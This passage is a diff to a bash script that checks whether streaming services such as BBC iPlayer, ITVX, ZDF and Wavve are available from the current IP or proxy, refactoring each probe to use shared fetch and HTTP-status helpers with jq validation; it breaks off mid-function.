-    body=$(curl_s "$stack" "https://cdn.mewatch.sg/api/items/97098/videos?delivery=stream%2Cprogressive&ff=idp%2Cldp%2Crpt%2Ccd&lang=en&resolution=External&segments=all" \
-        -sS --max-time 8 -A "$UA_CHROME" 2>/dev/null || true)
-    if [[ -z "$body" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-    elif [[ "$body" == *'"code":8002'* || "$body" == *"not permitted"* ]]; then
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0
+    reg_fetch "$stack" "https://cdn.mewatch.sg/api/items/97098/videos?delivery=stream%2Cprogressive&ff=idp%2Cldp%2Crpt%2Ccd&lang=en&resolution=External&segments=all"
+    reg_guard_http "$stack" "$out" && return
+    if [[ "$REG_BODY" == *'"code":8002'* || "${REG_BODY,,}" == *"not permitted"* || "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
         write_media_res "$out" "no" "" ""
-    elif [[ "${body,,}" == *"stream"* ]]; then
+    elif [[ "$REG_CODE" == "200" ]] && jq -e '(type == "array" and length > 0 and ((.[0].delivery // "") != "" or ((.[0].url // "") | startswith("http")))) or (type == "object" and ((.delivery // "") != "" or ((.url // "") | startswith("http"))))' <<<"$REG_BODY" >/dev/null 2>&1; then
         write_media_res "$out" "yes" "SG" ""
     else
-        write_media_res "$out" "no" "" ""
+        write_media_res "$out" "bad" "" ""
     fi
 }
 
 probe_reg_iqiyi() {
     local stack="$1" out="$2"
-    if [[ "$stack" == "6" && -z "$(resolve_aaaa "www.iq.com")" ]]; then
+    if [[ "$stack" == "6" && -z "$RAW_PROXY" && -z "$(resolve_aaaa "www.iq.com")" ]]; then
         write_media_res "$out" "noipv6" "" ""
         return
     fi
-    local hdrs reg
-    hdrs=$(curl_s "$stack" "https://www.iq.com/" -sSL -D - -o /dev/null --max-time 8 -A "$UA_CHROME" 2>/dev/null || true)
-    reg=$(printf '%s' "$hdrs" | grep -oE 'mod=[a-z]+' | head -n 1 | cut -d= -f2 | tr '[:lower:]' '[:upper:]' || true)
+    local hdr_f="${out}.h" code="" rc=0 reg=""
+    code=$(curl_s "$stack" "https://www.iq.com/" -sSL -D "$hdr_f" -o /dev/null --max-time 8 -A "$UA_CHROME" -w '%{http_code}' 2>/dev/null) || rc=$?
+    if [[ -f "$hdr_f" ]]; then
+        reg=$(grep -oE 'mod=[a-z]+' "$hdr_f" 2>/dev/null | tail -n 1 | cut -d= -f2 | tr '[:lower:]' '[:upper:]' || true)
+        rm -f "$hdr_f"
+    fi
     [[ "$reg" == "NTW" ]] && reg="TW"
-    if [[ -n "$reg" ]]; then
+    if ((rc == 28 || rc == 18)); then
+        write_media_res "$out" "bad" "" ""
+    elif [[ -z "$code" || "$code" == "000" ]]; then
+        [[ "$stack" == "6" && ( $rc -eq 6 || $rc -eq 7 ) ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
+    elif [[ "$code" == "429" ]]; then
+        write_media_res "$out" "limited" "$reg" ""
+    elif [[ "$code" =~ ^5[0-9]{2}$ ]]; then
+        write_media_res "$out" "bad" "$reg" ""
+    elif [[ "$reg" == "CN" ]]; then
+        write_media_res "$out" "cn" "CN" ""
+    elif [[ "$code" == "403" || "$code" == "451" ]]; then
+        write_media_res "$out" "no" "$reg" ""
+    elif [[ "$code" == "200" && -n "$reg" ]]; then
         write_media_res "$out" "yes" "$reg" ""
     else
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
+        write_media_res "$out" "bad" "" ""
     fi
 }
 
 probe_reg_wavve() {
     local stack="$1" out="$2"
-    local body
-    body=$(curl_s "$stack" "https://apis.wavve.com/fz/streaming?device=pc&partner=pooq&apikey=E5F3E0D30947AA5440556471321BB6D9&credential=none&service=wavve&pooqzone=none&region=kor&drm=pr&targetage=all&contentid=MV_C3001_C300000012559&contenttype=movie&hdr=sdr&videocodec=avc&audiocodec=ac3&issurround=n&format=normal&withinsubtitle=n&action=dash&protocol=dash&quality=auto&deviceModelId=Windows%2010&guid=1a8e9c88-6a3b-11ed-8584-eed06ef80652&lastplayid=none&authtype=cookie&isabr=y&ishevc=n" \
-        -sSL --max-time 8 -A "$UA_CHROME" 2>/dev/null || true)
-    if [[ -z "$body" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-    elif [[ "$body" == *"warning_kr"* || "$body" == *"warning_en"* || "$body" == *"403 Forbidden"* ]]; then
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0
+    reg_fetch "$stack" "https://apis.wavve.com/fz/streaming?device=pc&partner=pooq&apikey=E5F3E0D30947AA5440556471321BB6D9&credential=none&service=wavve&pooqzone=none&region=kor&drm=pr&targetage=all&contentid=MV_C3001_C300000012559&contenttype=movie&hdr=sdr&videocodec=avc&audiocodec=ac3&issurround=n&format=normal&withinsubtitle=n&action=dash&protocol=dash&quality=auto&deviceModelId=Windows%2010&guid=1a8e9c88-6a3b-11ed-8584-eed06ef80652&lastplayid=none&authtype=cookie&isabr=y&ishevc=n" -L
+    reg_guard_http "$stack" "$out" && return
+    if [[ "$REG_BODY" == *"warning_kr"* || "$REG_BODY" == *"warning_en"* || "$REG_BODY" == *"403 Forbidden"* || "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
         write_media_res "$out" "no" "" ""
-    elif [[ "$body" == *"playurl"* || "$body" == *"resultcode"* ]]; then
+    elif [[ "$REG_CODE" == "200" ]] && jq -e 'type == "object" and (((.playurl // "") != "") or (.awscookie != null))' <<<"$REG_BODY" >/dev/null 2>&1; then
         write_media_res "$out" "yes" "KR" ""
     else
-        write_media_res "$out" "no" "" ""
+        write_media_res "$out" "bad" "" ""
     fi
 }
 
 probe_reg_navertv() {
     local stack="$1" out="$2"
-    if [[ "$stack" == "6" && -z "$(resolve_aaaa "creatorhub-api.naver.com")" ]]; then
+    if [[ "$stack" == "6" && -z "$RAW_PROXY" && -z "$(resolve_aaaa "creatorhub-api.naver.com")" ]]; then
         write_media_res "$out" "noipv6" "" ""
         return
     fi
-    local body hcode err
-    body=$(curl_s "$stack" "https://creatorhub-api.naver.com/api/v9.0/clipviewer/card?userInteraction=true&seedType=SPECIFIC&seedMediaId=D5F6002B12B06B813F71A4FF41F6242F3596&serviceType=NAVER_TV&mediaType=SHORT_FORM" \
-        -sS --max-time 8 -A "$UA_CHROME" \
-        -H "Origin: https://m.naver.com" -H "Referer: https://m.naver.com/" -H "x-creator-hub-sid: clip" 2>/dev/null || true)
-    if [[ -z "$body" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0 hcode="" err="" has_content=""
+    reg_fetch "$stack" "https://creatorhub-api.naver.com/api/v9.0/clipviewer/card?userInteraction=true&seedType=SPECIFIC&seedMediaId=D5F6002B12B06B813F71A4FF41F6242F3596&serviceType=NAVER_TV&mediaType=SHORT_FORM" \
+        -H "Origin: https://m.naver.com" -H "Referer: https://m.naver.com/" -H "x-creator-hub-sid: clip"
+    reg_guard_http "$stack" "$out" && return
+    err=$(jq -r '.body.card.content.error.errorCode // empty' <<<"$REG_BODY" 2>/dev/null || true)
+    if [[ "$err" == "COUNTRY_LOCK" || "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
+        write_media_res "$out" "no" "" ""
         return
     fi
-    hcode=$(jq -r '.header.code // empty' <<<"$body" 2>/dev/null || true)
-    err=$(jq -r '.body.card.content.error.errorCode // empty' <<<"$body" 2>/dev/null || true)
-    if [[ "$err" == "COUNTRY_LOCK" ]]; then
-        write_media_res "$out" "no" "" ""
-    elif [[ "$hcode" == "0" && -z "$err" ]]; then
+    [[ "$REG_CODE" == "200" ]] || { write_media_res "$out" "bad" "" ""; return; }
+    hcode=$(jq -r '.header.code // empty' <<<"$REG_BODY" 2>/dev/null || true)
+    has_content=$(jq -r 'if (.body.card.content | type) == "object" and ((.body.card.content | keys | length) > 0) then "1" else "0" end' <<<"$REG_BODY" 2>/dev/null || echo "0")
+    if [[ "$hcode" == "0" && -z "$err" && "$has_content" == "1" ]]; then
         write_media_res "$out" "yes" "KR" ""
     else
         write_media_res "$out" "bad" "" ""
@@ -10994,240 +15459,251 @@ probe_reg_navertv() {
 }
 
 # GB & EU Regional Checks
-# Repaired BBC iPlayer check (supports CMAF vs-cmaf-push-uk as well as legacy vs-hls-push-uk)
 probe_reg_bbc() {
     local stack="$1" out="$2"
-    local body
-    body=$(curl_s "$stack" "https://open.live.bbc.co.uk/mediaselector/6/select/version/2.0/mediaset/pc/vpid/bbc_one_london/format/json/jsfunc/JS_callbacks0" \
-        -sSL --max-time 8 -A "$UA_CHROME" 2>/dev/null || true)
-    if [[ -z "$body" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-    elif [[ "$body" == *"geolocation"* ]]; then
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0
+    reg_fetch "$stack" "https://open.live.bbc.co.uk/mediaselector/6/select/version/2.0/mediaset/pc/vpid/bbc_one_london/format/json/jsfunc/JS_callbacks0" -L
+    reg_guard_http "$stack" "$out" && return
+    if [[ "${REG_BODY,,}" == *"service error"* || "${REG_BODY,,}" == *"temporarily unavailable"* || "${REG_BODY,,}" == *"temporary geolocation"* ]]; then
+        write_media_res "$out" "bad" "" ""
+    elif [[ "$REG_BODY" == *'"geolocation"'* || "${REG_BODY,,}" == *"ukonly"* || "${REG_BODY,,}" == *"not available in your location"* || "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
         write_media_res "$out" "no" "" ""
-    elif [[ "$body" =~ vs-(cmaf|hls)-push-uk|ak-uk-live|limelight-uk-live ]]; then
+    elif [[ "$REG_CODE" == "200" && "$REG_BODY" =~ vs-(cmaf|hls)-push-uk|ak-uk-live|limelight-uk-live ]]; then
         write_media_res "$out" "yes" "GB" ""
     else
-        write_media_res "$out" "no" "" ""
+        write_media_res "$out" "bad" "" ""
     fi
 }
 
 probe_reg_itvx() {
     local stack="$1" out="$2"
-    local body
-    body=$(curl_s "$stack" "https://magni.itv.com/playlist/itvonline/ITV/10_4782_0001.001" \
-        -sSL --max-time 8 -A "$UA_CHROME" \
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0
+    reg_fetch "$stack" "https://magni.itv.com/playlist/itvonline/ITV/10_4782_0001.001" -L \
         -H "Accept: application/vnd.itv.vod.playlist.v2+json" \
         -H "Content-Type: application/json" \
         -H "Origin: https://www.itv.com" -H "Referer: https://www.itv.com/" \
-        --data-raw '{"user":{"entitlements":[]},"device":{"manufacturer":"Chrome","model":"136.0.0.0","os":{"name":"Windows","version":"10","type":"desktop"}},"client":{"version":"4.1","id":"browser","supportsAdPods":true,"service":"itv.x","appversion":"2.237.0"},"variantAvailability":{"player":"dash","featureset":{"min":["mpeg-dash","widevine","outband-webvtt","hd","single-track"],"max":["mpeg-dash","widevine","outband-webvtt","hd","single-track"]},"platformTag":"dotcom"}}' 2>/dev/null || true)
-    if [[ -z "$body" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-    elif [[ "${body,,}" == *"outside of allowed geographic"* ]]; then
+        --data-raw '{"user":{"entitlements":[]},"device":{"manufacturer":"Chrome","model":"136.0.0.0","os":{"name":"Windows","version":"10","type":"desktop"}},"client":{"version":"4.1","id":"browser","supportsAdPods":true,"service":"itv.x","appversion":"2.237.0"},"variantAvailability":{"player":"dash","featureset":{"min":["mpeg-dash","widevine","outband-webvtt","hd","single-track"],"max":["mpeg-dash","widevine","outband-webvtt","hd","single-track"]},"platformTag":"dotcom"}}'
+    reg_guard_http "$stack" "$out" && return
+    if [[ "${REG_BODY,,}" == *"outside of allowed geographic"* || "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
         write_media_res "$out" "no" "" ""
-    elif [[ "$body" == *'"Playlist"'* ]]; then
+    elif [[ "$REG_CODE" == "200" ]] && jq -e '
+        def has_items:
+            type == "array" and
+            any(.[]; (type == "object" and length > 0) or (type == "string" and test("\\S")));
+        def media:
+            any((.MediaFiles, .Locations, .Streams); has_items);
+        type == "object" and (
+            .Playlist |
+            if type == "array" then has_items
+            elif type != "object" then false
+            elif has("Video") then
+                .Video |
+                if type != "object" then false
+                elif has("MediaFiles") or has("Locations") or has("Streams") then media
+                else any((.Base, .Url, .Href, .Stream, .Manifest); type == "string" and test("\\S"))
+                end
+            else media end
+        )
+    ' <<<"$REG_BODY" >/dev/null 2>&1; then
         write_media_res "$out" "yes" "GB" ""
     else
-        write_media_res "$out" "no" "" ""
+        write_media_res "$out" "bad" "" ""
     fi
 }
 
 probe_reg_channel4() {
     local stack="$1" out="$2"
-    local code
-    code=$(curl_s "$stack" "https://www.channel4.com/simulcast/channels/C4" -sL -o /dev/null --max-time 8 -A "$UA_CHROME" -w '%{http_code}' 2>/dev/null || true)
-    case "$code" in
-        "200") write_media_res "$out" "yes" "GB" "" ;;
-        "403"|"451") write_media_res "$out" "no" "" "" ;;
-        *) [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" "" ;;
-    esac
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0
+    reg_fetch "$stack" "https://www.channel4.com/simulcast/channels/C4" -L --compressed
+    reg_guard_http "$stack" "$out" && return
+    reg_url_on_domain "channel4\.com" || { write_media_res "$out" "bad" "" ""; return; }
+    if [[ "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
+        write_media_res "$out" "no" "" ""
+    elif [[ "$REG_CODE" == "200" ]] && ! reg_is_generic_html && \
+         { jq -e 'type == "object" and (has("slotInfo") or has("channel"))' <<<"$REG_BODY" >/dev/null 2>&1 || [[ "${REG_BODY,,}" == *"channel4"* || "${REG_BODY,,}" == *"channel 4"* ]]; }; then
+        write_media_res "$out" "yes" "GB" ""
+    else
+        write_media_res "$out" "bad" "" ""
+    fi
 }
 
 probe_reg_zdf() {
     local stack="$1" out="$2"
-    if [[ "$stack" == "6" && -z "$(resolve_aaaa "api.zdf.de")" ]]; then
+    if [[ "$stack" == "6" && -z "$RAW_PROXY" && -z "$(resolve_aaaa "api.zdf.de")" ]]; then
         write_media_res "$out" "noipv6" "" ""
         return
     fi
-    local ptmd m3u8 code
-    ptmd=$(curl_s "$stack" "https://api.zdf.de/tmd/2/ngplayer_2_5/live/ptmd/247onAir-201" \
-        -sS --max-time 8 -A "$UA_CHROME" \
-        -H "Api-Auth: Bearer 20c238b5345eb428d01ae5c748c5076f033dfcc7" 2>/dev/null || true)
-    if [[ -z "$ptmd" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-        return
-    fi
-    if [[ "$ptmd" == *"notAllowed"* ]]; then
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0 m3u8=""
+    reg_fetch "$stack" "https://api.zdf.de/tmd/2/ngplayer_2_5/live/ptmd/247onAir-201" \
+        -H "Api-Auth: Bearer 20c238b5345eb428d01ae5c748c5076f033dfcc7"
+    reg_guard_http "$stack" "$out" && return
+    if [[ "$REG_BODY" == *"notAllowed"* || "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
         write_media_res "$out" "no" "" ""
         return
     fi
-    m3u8=$(jq -r '.. | .uri? // empty' <<<"$ptmd" 2>/dev/null | grep '/de/.*\.m3u8' | head -n 1 || true)
-    [[ -z "$m3u8" ]] && m3u8=$(jq -r '.. | .uri? // empty' <<<"$ptmd" 2>/dev/null | grep '\.m3u8' | head -n 1 || true)
-    if [[ -z "$m3u8" ]]; then
+    [[ "$REG_CODE" == "200" ]] || { write_media_res "$out" "bad" "" ""; return; }
+    m3u8=$(jq -r '.. | .uri? // empty' <<<"$REG_BODY" 2>/dev/null | grep '/de/.*\.m3u8' | head -n 1 || true)
+    [[ -z "$m3u8" ]] && m3u8=$(jq -r '.. | .uri? // empty' <<<"$REG_BODY" 2>/dev/null | grep '\.m3u8' | head -n 1 || true)
+    [[ -n "$m3u8" ]] || { write_media_res "$out" "bad" "" ""; return; }
+
+    reg_fetch "$stack" "$m3u8" -L --max-time 6
+    reg_guard_http "$stack" "$out" && return
+    if [[ "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
+        write_media_res "$out" "no" "" ""
+    elif [[ "$REG_CODE" == "200" && "$REG_BODY" == *"#EXTM3U"* ]]; then
+        write_media_res "$out" "yes" "DE" ""
+    else
         write_media_res "$out" "bad" "" ""
-        return
     fi
-    code=$(curl_s "$stack" "$m3u8" -sSL -o /dev/null --max-time 6 -A "$UA_CHROME" -w '%{http_code}' 2>/dev/null || true)
-    case "$code" in
-        "200") write_media_res "$out" "yes" "DE" "" ;;
-        "403"|"451") write_media_res "$out" "no" "" "" ;;
-        *) [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" "" ;;
-    esac
 }
 
 probe_reg_molotov() {
     local stack="$1" out="$2"
-    if [[ "$stack" == "6" && -z "$(resolve_aaaa "fapi.molotov.tv")" ]]; then
+    if [[ "$stack" == "6" && -z "$RAW_PROXY" && -z "$(resolve_aaaa "fapi.molotov.tv")" ]]; then
         write_media_res "$out" "noipv6" "" ""
         return
     fi
-    local body res
-    body=$(curl_s "$stack" "https://fapi.molotov.tv/v1/open-europe/is-france" -sS --max-time 8 -A "$UA_CHROME" 2>/dev/null || true)
-    res=$(jq -r 'if .is_france == null then "" else (.is_france|tostring) end' <<<"$body" 2>/dev/null || true)
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0 res=""
+    reg_fetch "$stack" "https://fapi.molotov.tv/v1/open-europe/is-france"
+    reg_guard_http "$stack" "$out" && return
+    [[ "$REG_CODE" == "403" || "$REG_CODE" == "451" ]] && { write_media_res "$out" "no" "" ""; return; }
+    [[ "$REG_CODE" == "200" ]] || { write_media_res "$out" "bad" "" ""; return; }
+    res=$(jq -r 'if .is_france == null then "" else (.is_france|tostring) end' <<<"$REG_BODY" 2>/dev/null || true)
     case "$res" in
-        "true") write_media_res "$out" "yes" "FR" "" ;;
+        "true")  write_media_res "$out" "yes" "FR" "" ;;
         "false") write_media_res "$out" "no" "" "" ;;
-        *) [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" "" ;;
+        *)       write_media_res "$out" "bad" "" "" ;;
     esac
 }
 
 probe_reg_skyshowtime() {
     local stack="$1" out="$2"
-    if [[ "$stack" == "6" && -z "$(resolve_aaaa "www.skyshowtime.com")" ]]; then
+    if [[ "$stack" == "6" && -z "$RAW_PROXY" && -z "$(resolve_aaaa "www.skyshowtime.com")" ]]; then
         write_media_res "$out" "noipv6" "" ""
         return
     fi
-    local resp meta code="" url="" body reg
-    resp=$(curl_s "$stack" "https://www.skyshowtime.com/" -sSL --compressed --max-time 8 -A "$UA_CHROME" \
-        -w "\n_META_:%{http_code}|%{url_effective}" 2>/dev/null || true)
-    meta=$(printf '%s\n' "$resp" | grep '^_META_:' | tail -n 1 | tr -d '\r' || true)
-    if [[ "$meta" =~ ^_META_:([0-9]+)\|(.*)$ ]]; then
-        code="${BASH_REMATCH[1]}"
-        url="${BASH_REMATCH[2]}"
-    fi
-    body=$(printf '%s' "$resp" | sed '/^_META_:/d')
-    reg=$(printf '%s' "$body" | grep -oE '"territory":"[A-Z]{2}"' | head -n 1 | cut -d'"' -f4 || true)
-    if [[ -z "$code" || "$code" == "000" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-    elif [[ "$url" == *"where-can-i-stream"* || "$code" == "403" || "$code" == "451" || -z "$reg" || "$reg" == "XX" ]]; then
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0 reg=""
+    reg_fetch "$stack" "https://www.skyshowtime.com/" -L --compressed
+    reg_guard_http "$stack" "$out" && return
+    reg_url_on_domain "skyshowtime\.com" || { write_media_res "$out" "bad" "" ""; return; }
+    reg=$(printf '%s' "$REG_BODY" | grep -oE '"territory":"[A-Z]{2}"' | head -n 1 | cut -d'"' -f4 || true)
+    if [[ "${REG_URL,,}" == *"where-can-i-stream"* || "$REG_CODE" == "403" || "$REG_CODE" == "451" || "$reg" == "XX" ]]; then
         write_media_res "$out" "no" "" ""
-    elif [[ "$code" == "200" ]]; then
+    elif [[ "$REG_CODE" == "200" && -n "$reg" ]]; then
         write_media_res "$out" "yes" "$reg" ""
     else
-        write_media_res "$out" "no" "" ""
+        write_media_res "$out" "bad" "" ""
     fi
 }
 
 # Additional Verified Regional Probes (UK Sky/NOW, Channel 5, Discovery+, Pluto TV, US, JP, TW, HK, KR, EU, AU/NZ)
 probe_reg_sky_uk() {
     local stack="$1" out="$2"
-    local body st reg
-    body=$(curl_s "$stack" "https://ovp.nowtv.com/ls/localisation" -sS --max-time 8 -A "$UA_CHROME" \
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0 st="" reg="" err_c=""
+    reg_fetch "$stack" "https://ovp.nowtv.com/ls/localisation" \
         -H "x-skyott-appnamespace: NOWUK" \
         -H "x-skyott-proposition: NOWOTT" \
         -H "x-skyott-provider: NOWTV" \
         -H "x-skyott-territory: GB" \
         -H "x-skyott-device: COMPUTER" \
         -H "x-skyott-platform: PC" \
-        -H "x-skyott-language: en" 2>/dev/null || true)
-    if [[ -z "$body" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-        return
-    fi
-    st=$(jq -r '.territoryAvailabilityStatus // empty' <<<"$body" 2>/dev/null || true)
-    reg=$(jq -r '.headers."x-skyott-activeterritory" // empty' <<<"$body" 2>/dev/null || true)
-    if [[ "$st" == "AVAILABLE" ]]; then
+        -H "x-skyott-language: en"
+    reg_guard_http "$stack" "$out" && return
+    st=$(jq -r '.territoryAvailabilityStatus // empty' <<<"$REG_BODY" 2>/dev/null || true)
+    reg=$(jq -r '.headers."x-skyott-activeterritory" // empty' <<<"$REG_BODY" 2>/dev/null || true)
+    err_c=$(jq -r '.errorCode // empty' <<<"$REG_BODY" 2>/dev/null || true)
+    if [[ "$REG_CODE" == "200" && "$st" == "AVAILABLE" ]]; then
         [[ -z "$reg" || "$reg" == "XX" ]] && reg="GB"
         write_media_res "$out" "yes" "$reg" ""
-    elif [[ "$st" == "UNAVAILABLE" ]]; then
+    elif [[ "$st" == "UNAVAILABLE" || "$err_c" == "OVP_"* || "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
         write_media_res "$out" "no" "" ""
     else
-        write_media_res "$out" "no" "" ""
+        write_media_res "$out" "bad" "" ""
     fi
 }
 
 probe_reg_channel5() {
     local stack="$1" out="$2"
-    local res code url
-    res=$(curl_s "$stack" "https://www.channel5.com/api/fe-config" -sL -o /dev/null --max-time 8 -A "$UA_CHROME" -w '%{http_code}|%{url_effective}' 2>/dev/null || true)
-    code="${res%%|*}"; url="${res#*|}"
-    if [[ -z "$code" || "$code" == "000" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-    elif [[ "$url" == *"geo-restriction"* || "$code" == "403" || "$code" == "451" ]]; then
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0
+    reg_fetch "$stack" "https://www.channel5.com/api/fe-config" -L --compressed
+    reg_guard_http "$stack" "$out" && return
+    reg_url_on_domain "channel5\.com|my5\.tv" || { write_media_res "$out" "bad" "" ""; return; }
+    if [[ "${REG_URL,,}" == *"geo-restriction"* || "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
         write_media_res "$out" "no" "" ""
-    elif [[ "$code" == "200" ]]; then
+    elif [[ "$REG_CODE" == "200" ]] && ! reg_is_generic_html && \
+         { { [[ "${REG_BODY,,}" == *"channel5"* || "${REG_BODY,,}" == *"my5"* ]] && ! jq -e 'type == "object" and (length == 0 or has("error") or has("errors"))' <<<"$REG_BODY" >/dev/null 2>&1; } || \
+           jq -e 'type == "object" and (length > 0) and (has("error") | not) and (has("errors") | not)' <<<"$REG_BODY" >/dev/null 2>&1; }; then
         write_media_res "$out" "yes" "GB" ""
     else
-        write_media_res "$out" "no" "" ""
+        write_media_res "$out" "bad" "" ""
     fi
 }
 
 probe_reg_discovery() {
     local stack="$1" out="$2"
-    local body realm cc
-    body=$(curl_s "$stack" "https://global-prod.disco-api.com/bootstrapInfo" -sS --max-time 8 -A "$UA_CHROME" \
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0 realm="" cc=""
+    reg_fetch "$stack" "https://global-prod.disco-api.com/bootstrapInfo" \
         -H "origin: https://www.discoveryplus.com" -H "referer: https://www.discoveryplus.com/" \
         -H "x-disco-client: WEB:UNKNOWN:dplus_us:2.46.0" \
-        -H "x-disco-params: bid=dplus,hn=www.discoveryplus.com" 2>/dev/null || true)
-    if [[ -z "$body" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-        return
-    fi
-    realm=$(jq -r '.data.attributes.realm // empty' <<<"$body" 2>/dev/null || true)
-    cc=$(jq -r '.data.attributes.mainTerritoryCode // empty' <<<"$body" 2>/dev/null | tr '[:lower:]' '[:upper:]')
-    if [[ "$realm" == "dplusapac" || -z "$cc" ]]; then
+        -H "x-disco-params: bid=dplus,hn=www.discoveryplus.com"
+    reg_guard_http "$stack" "$out" && return
+    [[ "$REG_CODE" == "403" || "$REG_CODE" == "451" ]] && { write_media_res "$out" "no" "" ""; return; }
+    [[ "$REG_CODE" == "200" ]] && jq -e '(.data.attributes | type) == "object"' <<<"$REG_BODY" >/dev/null 2>&1 || { write_media_res "$out" "bad" "" ""; return; }
+    realm=$(jq -r '.data.attributes.realm // empty' <<<"$REG_BODY" 2>/dev/null || true)
+    cc=$(jq -r '.data.attributes.mainTerritoryCode // empty' <<<"$REG_BODY" 2>/dev/null | tr '[:lower:]' '[:upper:]')
+    if [[ "$realm" == "dplusapac" ]]; then
         write_media_res "$out" "no" "" ""
-    else
+    elif [[ "$cc" =~ ^[A-Z]{2}$ ]]; then
         write_media_res "$out" "yes" "$cc" ""
+    else
+        write_media_res "$out" "bad" "" ""
     fi
 }
 
 probe_reg_plutotv() {
     local stack="$1" out="$2"
-    local res code url seg
-    res=$(curl_s "$stack" "https://pluto.tv/" -sL -o /dev/null --max-time 8 -A "$UA_CHROME" -w '%{http_code}|%{url_effective}' 2>/dev/null || true)
-    code="${res%%|*}"; url="${res#*|}"
-    if [[ -z "$code" || "$code" == "000" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-    elif [[ "$url" == *"plutotv-is-not-available"* || "$code" == "403" || "$code" == "451" ]]; then
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0 seg=""
+    reg_fetch "$stack" "https://pluto.tv/" -L --compressed
+    reg_guard_http "$stack" "$out" && return
+    reg_url_on_domain "pluto\.tv" || { write_media_res "$out" "bad" "" ""; return; }
+    if [[ "${REG_URL,,}" == *"plutotv-is-not-available"* || "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
         write_media_res "$out" "no" "" ""
-    elif [[ "$code" == "200" ]]; then
-        seg=$(awk -F'/' '{print toupper($4)}' <<<"$url")
+    elif [[ "$REG_CODE" == "200" && "${REG_BODY,,}" == *"pluto"* ]] && ! reg_is_generic_html; then
+        seg=$(awk -F'/' '{print toupper($4)}' <<<"$REG_URL")
         [[ "$seg" == "GB_IE" ]] && seg="GB"
         [[ "$seg" == "GSA" ]] && seg="DE"
         [[ "$seg" == "LATAM" ]] && seg="MX"
         [[ ${#seg} -ne 2 ]] && seg="US"
         write_media_res "$out" "yes" "$seg" ""
     else
-        write_media_res "$out" "no" "" ""
+        write_media_res "$out" "bad" "" ""
     fi
 }
 
 probe_reg_amcplus() {
     local stack="$1" out="$2"
-    local res code url
-    res=$(curl_s "$stack" "https://www.amcplus.com/" -sL -o /dev/null --max-time 8 -A "$UA_CHROME" -w '%{http_code}|%{url_effective}' 2>/dev/null || true)
-    code="${res%%|*}"; url="${res#*|}"
-    if [[ -z "$code" || "$code" == "000" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-    elif [[ "$url" == *"geographic-restriction"* || "$code" == "403" || "$code" == "451" ]]; then
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0
+    reg_fetch "$stack" "https://www.amcplus.com/" -L --compressed
+    reg_guard_http "$stack" "$out" && return
+    reg_url_on_domain "amcplus\.com" || { write_media_res "$out" "bad" "" ""; return; }
+    if [[ "${REG_URL,,}" == *"geographic-restriction"* || "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
         write_media_res "$out" "no" "" ""
-    elif [[ "$code" == "200" ]]; then
+    elif [[ "$REG_CODE" == "200" && "${REG_BODY,,}" == *"amc"* ]] && ! reg_is_generic_html; then
         write_media_res "$out" "yes" "US" ""
     else
-        write_media_res "$out" "no" "" ""
+        write_media_res "$out" "bad" "" ""
     fi
 }
 
 probe_reg_philo() {
     local stack="$1" out="$2"
-    local body st cc
-    body=$(curl_s "$stack" "https://content-us-east-2-fastly-b.www.philo.com/geo" -sS --max-time 8 -A "$UA_CHROME" 2>/dev/null || true)
-    if [[ -z "$body" ]]; then
